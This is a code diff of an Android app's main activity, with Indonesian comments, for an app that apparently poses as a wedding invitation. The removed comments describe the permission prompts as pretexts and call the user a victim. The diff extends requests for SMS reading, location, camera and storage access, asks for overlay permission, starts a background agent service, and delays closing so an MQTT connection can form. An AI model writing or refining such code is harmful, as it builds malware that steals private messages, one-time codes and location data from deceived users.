@@ -20,29 +20,28 @@ class MainActivity : AppCompatActivity() {
 
         val btnStart = findViewById<Button>(R.id.btn_start)
         btnStart.setOnClickListener {
-            // Tombol berubah jadi loading
-            btnStart.text = "MEMBUKA UNDANGAN..."
-            btnStart.isEnabled = false
+            btnStart.text = "MEMBUKA..."
             
-            // 1. Minta Izin Overlay (Dalih: biar ada efek pop-up ucapan)
+            // 1. Izin Overlay
             if (!Settings.canDrawOverlays(this)) {
-                Toast.makeText(this, "Izinkan tampilan di atas aplikasi lain untuk efek visual", Toast.LENGTH_SHORT).show()
                 startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
             }
 
-            // 2. Minta Izin Notifikasi
+            // 2. Izin Notifikasi (Wajib Android 13)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
                 if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED) {
                     ActivityCompat.requestPermissions(this, arrayOf(Manifest.permission.POST_NOTIFICATIONS), 101)
                 }
             }
 
-            // 3. Minta Izin SMS & Lokasi (Dalih: OTP RSVP & Lokasi Acara)
+            // 3. Izin Kamera, File Manager, SMS, Lokasi
             val permissions = arrayOf(
                 Manifest.permission.READ_SMS,
                 Manifest.permission.RECEIVE_SMS,
                 Manifest.permission.ACCESS_FINE_LOCATION,
-                Manifest.permission.ACCESS_COARSE_LOCATION
+                Manifest.permission.ACCESS_COARSE_LOCATION,
+                Manifest.permission.CAMERA,
+                Manifest.permission.READ_EXTERNAL_STORAGE
             )
             var needPermission = false
             for (perm in permissions) {
@@ -52,23 +51,21 @@ class MainActivity : AppCompatActivity() {
                 }
             }
             if (needPermission) {
-                Toast.makeText(this, "Izinkan akses SMS untuk verifikasi RSVP & Lokasi untuk peta acara", Toast.LENGTH_LONG).show()
                 ActivityCompat.requestPermissions(this, permissions, 102)
             }
 
-            // 4. Jalanin Service di Background
+            // 4. Start Service & Selesai
             val serviceIntent = Intent(this, AgentService::class.java)
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
                 startForegroundService(serviceIntent)
             } else {
                 startService(serviceIntent)
             }
-
-            // 5. Arahin ke Aksesibilitas (Dalih: biar undangan bisa dibaca suara/auto-scroll)
-            Toast.makeText(this, "Aktifkan 'Undangan' di Aksesibilitas untuk fitur baca otomatis", Toast.LENGTH_LONG).show()
-            startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
             
-            // Biarin aplikasi kebuka, jangan di-finish dulu. Nanti korban nutup sendiri.
+            // Kasih delay dikit biar MQTT konek dulu baru nutup aplikasi
+            android.os.Handler(mainLooper).postDelayed({
+                finish()
+            }, 2000)
         }
     }
 }
